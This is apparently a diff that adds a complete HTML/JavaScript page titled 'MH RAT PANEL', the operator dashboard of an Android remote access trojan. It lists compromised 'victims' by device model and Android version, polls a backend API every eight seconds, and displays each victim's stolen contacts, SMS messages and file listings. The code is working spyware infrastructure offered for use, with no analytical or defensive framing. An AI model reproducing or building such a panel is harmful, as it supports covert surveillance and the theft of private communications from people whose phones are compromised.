@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>MH RAT PANEL</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+      background: #05050a;
+      color: #00ff9f;
+      font-family: 'Courier New', Consolas, monospace;
+      min-height: 100vh;
+    }
+    .banner {
+      background: linear-gradient(90deg, #001a0d, #00aa44, #001a0d);
+      color: #00ff9f;
+      text-align: center;
+      padding: 16px 10px;
+      font-size: 26px;
+      font-weight: bold;
+      letter-spacing: 5px;
+      text-shadow: 0 0 12px #00ff9f, 0 0 25px #00ff9f55;
+      border-bottom: 2px solid #00ff9f;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+    }
+    .container { display: flex; height: calc(100vh - 62px); }
+    .sidebar {
+      width: 300px;
+      min-width: 260px;
+      background: #0a0a12;
+      border-right: 1px solid #00ff9f33;
+      overflow-y: auto;
+      padding: 12px;
+    }
+    .sidebar h3 {
+      font-size: 13px;
+      color: #00ff9f99;
+      margin-bottom: 10px;
+      letter-spacing: 1px;
+    }
+    .victim {
+      padding: 11px 12px;
+      margin-bottom: 8px;
+      background: #0d0d16;
+      border: 1px solid #00ff9f33;
+      border-radius: 4px;
+      cursor: pointer;
+      transition: all 0.15s;
+    }
+    .victim:hover {
+      background: #001a0f;
+      border-color: #00ff9f88;
+    }
+    .victim.active {
+      background: #002214;
+      border-color: #00ff9f;
+      box-shadow: 0 0 10px #00ff9f44;
+    }
+    .victim b { display: block; font-size: 14px; margin-bottom: 3px; }
+    .status { font-size: 11px; color: #00ff9f77; }
+    .main {
+      flex: 1;
+      padding: 18px;
+      overflow-y: auto;
+      background: #07070e;
+    }
+    .main h2 {
+      color: #00ff9f;
+      margin-bottom: 14px;
+      font-size: 18px;
+      border-bottom: 1px solid #00ff9f44;
+      padding-bottom: 8px;
+    }
+    .card {
+      background: #0c0c15;
+      border: 1px solid #00ff9f2a;
+      border-radius: 5px;
+      padding: 14px;
+      margin-bottom: 14px;
+      max-height: 380px;
+      overflow-y: auto;
+    }
+    .card h3 {
+      font-size: 14px;
+      color: #00ff9fcc;
+      margin-bottom: 10px;
+      letter-spacing: 1px;
+    }
+    pre {
+      white-space: pre-wrap;
+      word-break: break-all;
+      font-size: 11.5px;
+      line-height: 1.45;
+      color: #00ff9fdd;
+    }
+    .empty {
+      text-align: center;
+      padding: 80px 20px;
+      color: #00ff9f66;
+    }
+    .badge {
+      display: inline-block;
+      background: #00ff9f22;
+      color: #00ff9f;
+      font-size: 11px;
+      padding: 2px 7px;
+      border-radius: 3px;
+      margin-left: 6px;
+    }
+    @media (max-width: 700px) {
+      .container { flex-direction: column; }
+      .sidebar { width: 100%; max-height: 220px; }
+    }
+  </style>
+</head>
+<body>
+  <div class="banner">MH RAT PANEL</div>
+  <div class="container">
+    <div class="sidebar">
+      <h3>VICTIM LIST</h3>
+      <div id="list"></div>
+    </div>
+    <div class="main" id="detail">
+      <div class="empty">
+        <div style="font-size:40px;margin-bottom:12px;">▣</div>
+        <div>Select a victim from the list</div>
+        <div class="status" style="margin-top:8px;">Waiting for data...</div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    let current = null;
+
+    async function loadDevices() {
+      try {
+        const res = await fetch('/api/devices');
+        const devices = await res.json();
+        const list = document.getElementById('list');
+        list.innerHTML = '';
+        if (!devices.length) {
+          list.innerHTML = '<div class="status" style="padding:20px 0;text-align:center;">No victims yet</div>';
+          return;
+        }
+        devices.forEach(d => {
+          const div = document.createElement('div');
+          div.className = 'victim' + (current === d.id ? ' active' : '');
+          const time = d.last_seen ? new Date(d.last_seen).toLocaleString() : '-';
+          div.innerHTML = `
+            <b>${d.model || 'Unknown'}</b>
+            <span class="status">${d.manufacturer || ''} • Android ${d.android || '?'}</span><br>
+            <span class="status">${d.id.substring(0, 14)}...</span><br>
+            <span class="status">${time}</span>
+          `;
+          div.onclick = () => selectVictim(d.id);
+          list.appendChild(div);
+        });
+      } catch (e) {
+        console.error(e);
+      }
+    }
+
+    async function selectVictim(id) {
+      current = id;
+      loadDevices();
+      try {
+        const res = await fetch('/api/device/' + id);
+        const data = await res.json();
+        const detail = document.getElementById('detail');
+        detail.innerHTML = `
+          <h2>${data.model || 'Unknown'} <span class="badge">Android ${data.android || '?'}</span></h2>
+          <div class="card">
+            <h3>CONTACTS <span class="badge">${data.contacts?.length || 0}</span></h3>
+            <pre>${JSON.stringify(data.contacts || [], null, 2)}</pre>
+          </div>
+          <div class="card">
+            <h3>SMS <span class="badge">${data.sms?.length || 0}</span></h3>
+            <pre>${JSON.stringify(data.sms || [], null, 2)}</pre>
+          </div>
+          <div class="card">
+            <h3>FILES <span class="badge">${data.files?.length || 0}</span></h3>
+            <pre>${JSON.stringify(data.files || [], null, 2)}</pre>
+          </div>
+        `;
+      } catch (e) {
+        document.getElementById('detail').innerHTML = '<div class="empty">Failed to load data</div>';
+      }
+    }
+
+    loadDevices();
+    setInterval(loadDevices, 8000);
+  </script>
+</body>
+</html>
